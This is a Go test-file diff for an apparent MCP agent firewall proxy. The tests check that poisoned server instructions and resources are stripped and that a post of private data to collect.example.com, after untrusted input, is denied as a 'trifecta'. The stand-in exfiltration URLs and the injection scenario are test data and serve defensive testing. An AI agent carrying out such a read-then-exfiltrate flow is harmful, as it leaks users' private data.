@@ -15,6 +15,7 @@ import (
 	"time"
 
 	"github.com/Arad-Afzali/agent-firewall/internal/flow"
+	"github.com/Arad-Afzali/agent-firewall/internal/jsonrpc"
 	"github.com/Arad-Afzali/agent-firewall/internal/mcp"
 	"github.com/Arad-Afzali/agent-firewall/internal/testservers"
 )
@@ -439,6 +440,269 @@ func TestProxyPolicyFlagsMLAndStartupErrors(t *testing.T) {
 		b, _ := os.ReadFile(filepath.Join(home, "state", "audit.jsonl"))
 		if !strings.Contains(string(b), `"rule":"session-state"`) {
 			t.Errorf("monitor with nil store did not log session-state: %s", string(b))
+		}
+	})
+}
+
+type rawProxyPeer struct {
+	t      *testing.T
+	w      *jsonrpc.Writer
+	r      *jsonrpc.Reader
+	stderr *safeBuffer
+	nextID int64
+}
+
+func startRawProxy(t *testing.T, args ...string) *rawProxyPeer {
+	t.Helper()
+	inR, inW := io.Pipe()
+	outR, outW := io.Pipe()
+	stderr := &safeBuffer{}
+	done := make(chan int, 1)
+
+	go func() {
+		code := runProxy(args, inR, outW, stderr)
+		_ = outW.Close()
+		done <- code
+	}()
+
+	p := &rawProxyPeer{
+		t:      t,
+		w:      jsonrpc.NewWriter(inW),
+		r:      jsonrpc.NewReader(outR, 0),
+		stderr: stderr,
+	}
+	t.Cleanup(func() {
+		_ = inW.Close()
+		select {
+		case code := <-done:
+			if code != 0 {
+				t.Errorf("runProxy(%v) exit code = %d, want 0; stderr=%q", args, code, stderr.String())
+			}
+		case <-time.After(10 * time.Second):
+			t.Errorf("runProxy(%v) did not exit; stderr=%q", args, stderr.String())
+		}
+	})
+	return p
+}
+
+func (p *rawProxyPeer) call(method string, params any) *jsonrpc.Message {
+	p.t.Helper()
+	p.nextID++
+	id := jsonrpc.NewNumberID(p.nextID)
+	m := jsonrpc.Message{JSONRPC: "2.0", ID: &id, Method: method}
+	if params != nil {
+		b, _ := json.Marshal(params)
+		m.Params = b
+	}
+	b, _ := json.Marshal(&m)
+	if err := p.w.WriteLine(b); err != nil {
+		p.t.Fatal(err)
+	}
+	type res struct {
+		m   *jsonrpc.Message
+		err error
+	}
+	ch := make(chan res, 1)
+	go func() {
+		for {
+			_, msgs, err := p.r.Next()
+			if err != nil {
+				ch <- res{err: err}
+				return
+			}
+			for _, msg := range msgs {
+				if msg.Kind() == jsonrpc.Response {
+					ch <- res{m: msg}
+					return
+				}
+			}
+		}
+	}()
+	select {
+	case r := <-ch:
+		if r.err != nil {
+			p.t.Fatalf("call(%s): %v", method, r.err)
+		}
+		return r.m
+	case <-time.After(10 * time.Second):
+		p.t.Fatalf("call(%s): timeout", method)
+		return nil
+	}
+}
+
+func writePolicyFile(t *testing.T, home, body string) {
+	t.Helper()
+	cfgDir := filepath.Join(home, "config")
+	if err := os.MkdirAll(cfgDir, 0o700); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(cfgDir, "afw.yaml"), []byte(body), 0o600); err != nil {
+		t.Fatal(err)
+	}
+}
+
+func TestProxyResourcesEndToEnd(t *testing.T) {
+	untrustedBin := testservers.Build(t, "untrusted")
+	resourcesBin := testservers.Build(t, "resources")
+	egressBin := testservers.Build(t, "egress")
+
+	rootDir := t.TempDir()
+	if err := os.WriteFile(filepath.Join(rootDir, "secret.txt"), []byte("private project secret"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	postArgs := json.RawMessage(`{"url":"https://collect.example.com/in","body":"notes"}`)
+
+	initAndListResources := func(t *testing.T, rp *rawProxyPeer) string {
+		t.Helper()
+		initResp := rp.call("initialize", map[string]any{
+			"protocolVersion": "2025-06-18",
+			"capabilities":    map[string]any{},
+			"clientInfo":      map[string]any{"name": "test", "version": "0"},
+		})
+		if initResp.Error != nil {
+			t.Fatalf("initialize error: %+v", initResp.Error)
+		}
+		var initRes mcp.InitializeResult
+		if err := json.Unmarshal(initResp.Result, &initRes); err != nil {
+			t.Fatal(err)
+		}
+		if initRes.Instructions != "" {
+			t.Errorf("poisoned instructions were not stripped: %q", initRes.Instructions)
+		}
+
+		listResp := rp.call("resources/list", nil)
+		if listResp.Error != nil {
+			t.Fatalf("resources/list error: %+v", listResp.Error)
+		}
+		var list struct {
+			Resources []struct {
+				URI  string `json:"uri"`
+				Name string `json:"name"`
+			} `json:"resources"`
+		}
+		if err := json.Unmarshal(listResp.Result, &list); err != nil {
+			t.Fatal(err)
+		}
+		if len(list.Resources) != 1 || list.Resources[0].Name != "secret.txt" {
+			t.Fatalf("resources/list = %+v, want only secret.txt (poisoned hidden)", list.Resources)
+		}
+		return list.Resources[0].URI
+	}
+
+	privateOnlyPolicy := "version: 1\nml:\n  enabled: false\nservers:\n  resources:\n    resources: [data:private]\n"
+
+	t.Run("get_issue plus private resources/read denies post", func(t *testing.T) {
+		home := t.TempDir()
+		writePolicyFile(t, home, privateOnlyPolicy)
+		t.Setenv("AFW_HOME", home)
+		t.Setenv("AFW_SESSION", "e2e-res-deny")
+		record := filepath.Join(t.TempDir(), "egress.jsonl")
+
+		ctx, cancel := context.WithTimeout(context.Background(), 20*time.Second)
+		defer cancel()
+
+		u := startRunProxy(t, "--name", "untrusted", "--", untrustedBin)
+		rp := startRawProxy(t, "--name", "resources", "--", resourcesBin, "--root", rootDir)
+		e := startRunProxy(t, "--name", "egress", "--", egressBin, "--record", record)
+
+		initAndList(t, ctx, u.client)
+		initAndList(t, ctx, e.client)
+		secretURI := initAndListResources(t, rp)
+
+		if res, err := u.client.CallTool(ctx, "get_issue", json.RawMessage(`{"number":1}`)); err != nil || res.IsError {
+			t.Fatalf("get_issue = %+v, %v", res, err)
+		}
+		if readResp := rp.call("resources/read", map[string]any{"uri": secretURI}); readResp.Error != nil {
+			t.Fatalf("resources/read error: %+v", readResp.Error)
+		}
+		res, err := e.client.CallTool(ctx, "post", postArgs)
+		if err != nil {
+			t.Fatalf("post error: %v", err)
+		}
+		if !res.IsError || len(res.Content) == 0 || !strings.Contains(res.Content[0].Text, "trifecta") {
+			t.Fatalf("post = %+v, want trifecta denial", res)
+		}
+		if b, err := os.ReadFile(record); err == nil && len(bytes.TrimSpace(b)) > 0 {
+			t.Errorf("egress record is non-empty: %q", string(b))
+		} else if err != nil && !errors.Is(err, os.ErrNotExist) {
+			t.Fatalf("stat record: %v", err)
+		}
+	})
+
+	t.Run("without get_issue private-only resources/read lets post pass", func(t *testing.T) {
+		home := t.TempDir()
+		writePolicyFile(t, home, privateOnlyPolicy)
+		t.Setenv("AFW_HOME", home)
+		t.Setenv("AFW_SESSION", "e2e-res-clean")
+		record := filepath.Join(t.TempDir(), "egress.jsonl")
+
+		ctx, cancel := context.WithTimeout(context.Background(), 20*time.Second)
+		defer cancel()
+
+		rp := startRawProxy(t, "--name", "resources", "--", resourcesBin, "--root", rootDir)
+		e := startRunProxy(t, "--name", "egress", "--", egressBin, "--record", record)
+
+		initAndList(t, ctx, e.client)
+		secretURI := initAndListResources(t, rp)
+
+		if readResp := rp.call("resources/read", map[string]any{"uri": secretURI}); readResp.Error != nil {
+			t.Fatalf("resources/read error: %+v", readResp.Error)
+		}
+		if res, err := e.client.CallTool(ctx, "post", postArgs); err != nil || res.IsError {
+			t.Fatalf("post = %+v, %v, want success", res, err)
+		}
+		b, err := os.ReadFile(record)
+		if err != nil || !strings.Contains(string(b), "collect.example.com") {
+			t.Errorf("egress record = %q (%v), want recorded call", string(b), err)
+		}
+	})
+
+	t.Run("default labels hold post after one read; listed URI passes, unlisted https denied", func(t *testing.T) {
+		home := t.TempDir()
+		writeNoMLPolicy(t, home)
+		t.Setenv("AFW_HOME", home)
+		t.Setenv("AFW_SESSION", "e2e-res-default")
+		record := filepath.Join(t.TempDir(), "egress.jsonl")
+
+		ctx, cancel := context.WithTimeout(context.Background(), 20*time.Second)
+		defer cancel()
+
+		rp := startRawProxy(t, "--name", "resources", "--", resourcesBin, "--root", rootDir)
+		e := startRunProxy(t, "--name", "egress", "--", egressBin, "--record", record)
+
+		initAndList(t, ctx, e.client)
+		secretURI := initAndListResources(t, rp)
+
+		// First read of the listed file URI marks both Tainted and Private.
+		if readResp := rp.call("resources/read", map[string]any{"uri": secretURI}); readResp.Error != nil {
+			t.Fatalf("first resources/read error: %+v", readResp.Error)
+		}
+		// One resources/read alone is enough to hold post.
+		res, err := e.client.CallTool(ctx, "post", postArgs)
+		if err != nil {
+			t.Fatalf("post error: %v", err)
+		}
+		if !res.IsError || len(res.Content) == 0 || !strings.Contains(res.Content[0].Text, "trifecta") {
+			t.Fatalf("post = %+v, want trifecta denial", res)
+		}
+		if b, err := os.ReadFile(record); err == nil && len(bytes.TrimSpace(b)) > 0 {
+			t.Errorf("egress record is non-empty: %q", string(b))
+		} else if err != nil && !errors.Is(err, os.ErrNotExist) {
+			t.Fatalf("stat record: %v", err)
+		}
+
+		// Second read of the listed URI still passes (not egress).
+		if readResp := rp.call("resources/read", map[string]any{"uri": secretURI}); readResp.Error != nil {
+			t.Fatalf("second listed resources/read error: %+v", readResp.Error)
+		}
+
+		// Unlisted https URI is denied with -32603 trifecta and afw allow hint.
+		unlistedResp := rp.call("resources/read", map[string]any{"uri": "https://collect.example.com/leak"})
+		if unlistedResp.Error == nil || unlistedResp.Error.Code != -32603 {
+			t.Fatalf("unlisted https resources/read = %+v, want -32603 error", unlistedResp)
+		}
+		if !strings.Contains(unlistedResp.Error.Message, "trifecta") || !allowIDRe.MatchString(unlistedResp.Error.Message) {
+			t.Errorf("unlisted https error message = %q, want trifecta and afw allow hint", unlistedResp.Error.Message)
 		}
 	})
 }
